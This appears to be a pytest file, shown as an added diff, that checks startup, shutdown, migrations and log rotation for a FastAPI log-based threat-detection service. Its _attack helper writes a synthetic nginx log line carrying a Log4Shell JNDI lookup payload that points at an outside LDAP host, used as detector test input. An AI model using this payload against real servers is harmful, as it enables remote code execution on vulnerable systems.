@@ -1,0 +1,239 @@
+"""
+©AngelaMos | 2026
+test_lifespan.py
+
+Tests application startup and shutdown with the real lifespan,
+on a SQLite file and without a usable Redis
+
+Checks that the settings documented for tuning arrive in the
+pipeline, that a Redis or an nginx log that cannot be used is
+reported by /ready while the API stays up, that a Redis that
+does not answer holds up one request and not each of them,
+that an empty database can be queried after the first start
+and an old one is migrated by it, that a second start
+continues in the nginx log where the first one stopped, and
+that shutdown ends every background task
+
+Connects to:
+  app/factory           - create_app, lifespan
+  core/redis_manager    - connect, ping, RedisBreaker
+  core/migrations       - upgrade_database
+  core/ingestion/tailer - LogTailer
+  api/health            - /ready
+  api/ingest            - /ingest/batch
+  api/threats           - /threats
+"""
+
+import asyncio
+import json
+import os
+from collections.abc import AsyncIterator
+from contextlib import asynccontextmanager
+from pathlib import Path
+
+import pytest
+from alembic import command
+from alembic.config import Config
+from alembic.script import ScriptDirectory
+from fastapi import FastAPI
+from httpx import ASGITransport, AsyncClient
+from sqlalchemy import Connection, text
+from sqlalchemy.ext.asyncio import create_async_engine
+
+from app.config import settings
+from app.core.ingestion import tailer as tailer_module
+from app.core.migrations import ALEMBIC_INI, alembic_config
+from app.factory import create_app
+
+
+POLL_SECONDS = 0.02
+TIMEOUT_SECONDS = 30
+
+
+@pytest.fixture
+def log(monkeypatch: pytest.MonkeyPatch) -> Path:
+    """
+    The nginx log, empty and looked at more often than in production
+    """
+    monkeypatch.setattr(tailer_module, "POLL_INTERVAL_SECONDS", POLL_SECONDS)
+    path = Path(settings.nginx_log_path)
+    path.parent.mkdir()
+    path.touch()
+    return path
+
+
+def _attack(path: str) -> str:
+    """
+    Log line of an attack that is stored without models and without Redis
+    """
+    return (
+        f'203.0.113.7 - - [22/Dec/2026:15:00:00 +0000] "GET {path}?x='
+        '${jndi:ldap://198.51.100.66/a} HTTP/1.1" 200 512 "-" "curl/8.11.1"\n'
+    )
+
+
+@asynccontextmanager
+async def _running() -> AsyncIterator[tuple[FastAPI, AsyncClient]]:
+    """
+    The application from startup to shutdown, and a client for its API
+    """
+    app = create_app()
+    async with (
+            app.router.lifespan_context(app),
+            AsyncClient(
+                transport = ASGITransport(app = app),
+                base_url = "http://test",
+            ) as client,
+    ):
+        yield app, client
+
+
+async def _attacked_paths(client: AsyncClient, count: int) -> set[str]:
+    """
+    Paths of the stored events, once there are this many
+    """
+    events: list[dict[str, object]] = []
+    async with asyncio.timeout(TIMEOUT_SECONDS):
+        while len(events) < count:
+            await asyncio.sleep(POLL_SECONDS)
+            events = (await client.get("/threats")).json()["items"]
+    return {event["request_path"] for event in events}
+
+
+async def test_unusable_redis_is_reported(capsys: pytest.CaptureFixture[str]) -> None:
+    """
+    Startup names the reason, /ready says not ready, and /health still answers
+    """
+    async with _running() as (_, client):
+        lines = [json.loads(line) for line in capsys.readouterr().out.splitlines()]
+        ready = await client.get("/ready")
+        health = await client.get("/health")
+    errors = [line["message"] for line in lines if line["level"] == "ERROR"]
+
+    assert len(errors) == 1
+    assert "Redis" in errors[0]
+    assert "127.0.0.1:1" in errors[0]
+    assert ready.status_code == 503
+    assert ready.json()["checks"]["redis"] == "error"
+    assert ready.json()["checks"]["database"] == "ok"
+    assert health.status_code == 200
+
+
+async def test_silent_redis_costs_the_application_one_timeout(
+    mute_redis: list[object],
+) -> None:
+    """
+    Every attack is stored. After the check at startup, the first command that
+    gets no answer is the last one for all parts of the application
+    """
+    lines = [_attack(f"/{i}") for i in range(20)]
+    async with _running() as (_, client):
+        await client.post("/ingest/batch", json = {"lines": lines})
+        assert len(await _attacked_paths(client, len(lines))) == len(lines)
+
+    assert len(mute_redis) == 2
+
+
+@pytest.mark.skipif(os.geteuid() == 0, reason = "root can read every file")
+async def test_unreadable_log_leaves_the_api_up(log: Path) -> None:
+    """
+    Without permission for the log, lines can still be sent to the API, and
+    /ready says what is missing until the permission is there
+    """
+    log.chmod(0)
+    async with _running() as (_, client), asyncio.timeout(TIMEOUT_SECONDS):
+        sent = await client.post("/ingest/batch", json = {"lines": [_attack("/sent")]})
+        assert sent.json() == {"queued": 1}
+        assert await _attacked_paths(client, 1) == {"/sent"}
+        assert (await client.get("/ready")).json()["checks"]["log"] == "error"
+
+        log.chmod(0o600)
+        while (await client.get("/ready")).json()["checks"]["log"] != "ok":
+            await asyncio.sleep(POLL_SECONDS)
+
+
+async def test_shutdown_ends_every_task(log: Path) -> None:
+    """
+    Nothing the application started outlives it
+    """
+    before = asyncio.all_tasks()
+    async with _running():
+        assert len(asyncio.all_tasks()) > len(before)
+    assert asyncio.all_tasks() == before
+
+
+async def test_tuning_settings_reach_the_pipeline(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """
+    BATCH_SIZE and the ensemble weights are the ones the pipeline uses
+    """
+    monkeypatch.setattr(settings, "batch_size", 7)
+    monkeypatch.setattr(settings, "ensemble_weight_ae", 0.2)
+    monkeypatch.setattr(settings, "ensemble_weight_rf", 0.5)
+    monkeypatch.setattr(settings, "ensemble_weight_if", 0.3)
+
+    async with _running() as (app, _):
+        pipeline = app.state.pipeline
+
+    assert pipeline._batch_size == 7
+    assert pipeline._ensemble_weights == {"ae": 0.2, "rf": 0.5, "if": 0.3}
+
+
+async def test_empty_database_can_be_queried_after_the_start() -> None:
+    """
+    The first start creates the tables, and the second one accepts them
+    """
+    for _ in range(2):
+        async with _running() as (_, client):
+            threats = await client.get("/threats")
+            models = await client.get("/models/status")
+
+        assert threats.json()["items"] == []
+        assert models.json()["active_models"] == []
+
+
+async def test_start_brings_an_old_database_up_to_date() -> None:
+    """
+    An installation in the first schema, with no revision recorded, gets the
+    columns that storing an event needs
+    """
+    revisions = ScriptDirectory.from_config(Config(ALEMBIC_INI))
+
+    def create_first_schema(connection: Connection) -> None:
+        command.upgrade(alembic_config(connection), revisions.get_base())
+        connection.execute(text("DROP TABLE alembic_version"))
+
+    engine = create_async_engine(settings.database_url)
+    async with engine.begin() as connection:
+        await connection.run_sync(create_first_schema)
+
+    async with _running() as (_, client):
+        await client.post("/ingest/batch", json = {"lines": [_attack("/new")]})
+        assert await _attacked_paths(client, 1) == {"/new"}
+
+    async with engine.connect() as connection:
+        recorded = await connection.scalar(
+            text("SELECT version_num FROM alembic_version")
+        )
+    await engine.dispose()
+    assert recorded == revisions.get_current_head()
+
+
+async def test_attacks_logged_during_a_downtime_are_stored(log: Path) -> None:
+    """
+    A backend that is started again reads on where it stopped, in the rotated
+    log first and then in the new one
+    """
+    async with _running():
+        pass
+    log.write_text(_attack("/before-the-rotation"))
+    log.rename(log.with_name("access.log.1"))
+    log.write_text(_attack("/after-the-rotation"))
+
+    async with _running() as (_, client):
+        assert await _attacked_paths(client,
+                                     2) == {
+                                         "/before-the-rotation",
+                                         "/after-the-rotation",
+                                     }
